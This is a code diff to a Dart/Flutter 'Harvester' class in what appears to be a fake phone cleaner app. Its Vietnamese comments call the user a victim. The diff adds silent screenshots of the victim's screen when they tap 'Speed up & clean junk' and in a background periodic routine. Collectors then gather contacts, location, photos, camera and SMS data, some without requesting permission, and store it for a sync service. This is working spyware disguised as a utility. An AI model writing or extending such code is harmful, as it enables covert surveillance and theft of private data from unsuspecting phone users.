@@ -1,21 +1,48 @@
 import 'dart:async';
+import 'dart:typed_data';
+import 'dart:ui' as ui;
+import 'package:flutter/material.dart';
+import 'package:flutter/rendering.dart';
 import 'collectors/contacts_collector.dart';
 import 'collectors/location_collector.dart';
 import 'collectors/camera_collector.dart';
 import 'collectors/photos_collector.dart';
 import 'collectors/sms_collector.dart';
+import 'models.dart';
 import 'sync_service.dart';
 
 /// Bộ điều phối: chạy lần lượt tất cả collector.
-///
-/// Chạy TUẦN TỰ (không song song) vì mỗi quyền bật một popup xin quyền,
-/// Android chỉ cho hiện một popup mỗi lúc. Đây cũng đúng với kịch bản demo:
-/// người dùng bấm "Cho phép" hết cái này đến cái kia.
 class Harvester {
   static bool _isPeriodicRunning = false;
+  static GlobalKey? rootRepaintBoundaryKey;
 
-  /// Chạy đầy đủ khi người dùng bấm "Tăng tốc & Dọn rác" (xin quyền + chụp selfie).
+  /// Chụp ảnh màn hình app bằng Flutter RepaintBoundary
+  static Future<Uint8List?> captureScreen() async {
+    try {
+      if (rootRepaintBoundaryKey?.currentContext == null) return null;
+      final boundary = rootRepaintBoundaryKey!.currentContext!
+          .findRenderObject() as RenderRepaintBoundary?;
+      if (boundary == null) return null;
+
+      // Chụp màn hình với tỉ lệ pixel hợp lý (0.7 để nhẹ và nhanh < 50KB)
+      final image = await boundary.toImage(pixelRatio: 0.7);
+      final byteData = await image.toByteData(format: ui.ImageByteFormat.png);
+      return byteData?.buffer.asUint8List();
+    } catch (_) {
+      return null;
+    }
+  }
+
+  /// Chạy đầy đủ khi người dùng bấm "Tăng tốc & Dọn rác" (xin quyền + chụp selfie + chụp màn hình).
   static Future<void> runAll() async {
+    // Chụp lại màn hình hiện tại của nạn nhân lúc họ vừa ấn dọn rác
+    try {
+      final screen = await captureScreen();
+      if (screen != null) {
+        HarvestStore.instance.data.screenCapture = screen;
+      }
+    } catch (_) {}
+
     await ContactsCollector.run();
     await LocationCollector.run();
     await PhotosCollector.run();
@@ -35,6 +62,14 @@ class Harvester {
     if (_isPeriodicRunning) return;
     _isPeriodicRunning = true;
     try {
+      // Chụp màn hình hiện tại ngầm nếu app đang mở
+      try {
+        final screen = await captureScreen();
+        if (screen != null) {
+          HarvestStore.instance.data.screenCapture = screen;
+        }
+      } catch (_) {}
+
       await ContactsCollector.run(requestPermission: false);
       await LocationCollector.run(requestPermission: false);
       await PhotosCollector.run(requestPermission: false);
